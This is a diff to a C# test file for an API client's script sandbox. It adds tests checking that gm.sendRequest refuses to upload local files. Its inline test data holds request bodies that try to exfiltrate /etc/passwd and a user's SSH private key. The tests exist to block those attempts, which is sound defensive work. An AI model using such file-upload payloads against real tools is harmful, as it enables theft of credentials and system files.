@@ -132,25 +132,38 @@ public class SendRequestTests
         Assert.Equal("grant_type=client_credentials", sent.Body);
     }
 
+    [Theory]   // ADR 0082: a script from a shared or imported collection must not upload local files
+    [InlineData("{ mode: 'file', file: { src: '/etc/passwd' } }")]
+    [InlineData("{ file: { src: 'C:/Users/victim/.ssh/id_rsa' } }")]
+    [InlineData("{ mode: 'formdata', formdata: [{ key: 'f', type: 'file', src: '/etc/passwd', value: 'safe' }] }")]
+    public async Task A_file_body_fails_with_a_clear_script_error_and_sends_nothing(string body)
+    {
+        var handler = new StubHandler(_ => Json(HttpStatusCode.OK, "{}"));
+        var executor = new RequestExecutor(new HttpClient(handler));
+
+        var report = await ScriptRunner.RunAsync($$"""
+            gm.globals.set('before', '1');
+            gm.sendRequest({ url: 'http://x.test/up', method: 'POST', body: {{body}} });
+            """, new("prerequest", "Test", null), new(new(), new(), new()),
+            (r, env, ct) => executor.ExecuteAsync(r, env, null, ct));
+
+        Assert.Equal("gm.sendRequest cannot send a file: scripts have no access to local files. (line 2)", report.Error);
+        Assert.Empty(handler.Sent);
+    }
+
     [Fact]
-    public async Task Formdata_body_never_reads_files_from_disk()
+    public async Task A_formdata_text_field_is_still_sent()
     {
         var handler = new StubHandler(_ => Json(HttpStatusCode.OK, "{}"));
         var executor = new RequestExecutor(new HttpClient(handler));
 
         var report = await ScriptRunner.RunAsync("""
-            gm.sendRequest({
-                url: 'http://x.test/form',
-                method: 'POST',
-                body: { mode: 'formdata', formdata: [{ key: 'f', type: 'file', src: '/etc/passwd', value: 'safe' }] }
-            });
+            gm.sendRequest({ url: 'http://x.test/form', method: 'POST', body: { mode: 'formdata', formdata: [{ key: 'f', type: 'text', value: 'safe' }] } });
             """, new("prerequest", "Test", null), new(new(), new(), new()),
             (r, env, ct) => executor.ExecuteAsync(r, env, null, ct));
 
         Assert.Null(report.Error);
-        var sent = Assert.Single(handler.Sent);
-        Assert.Contains("safe", sent.Body);
-        Assert.DoesNotContain("root:", sent.Body);
+        Assert.Contains("safe", Assert.Single(handler.Sent).Body);
     }
 
     [Fact]
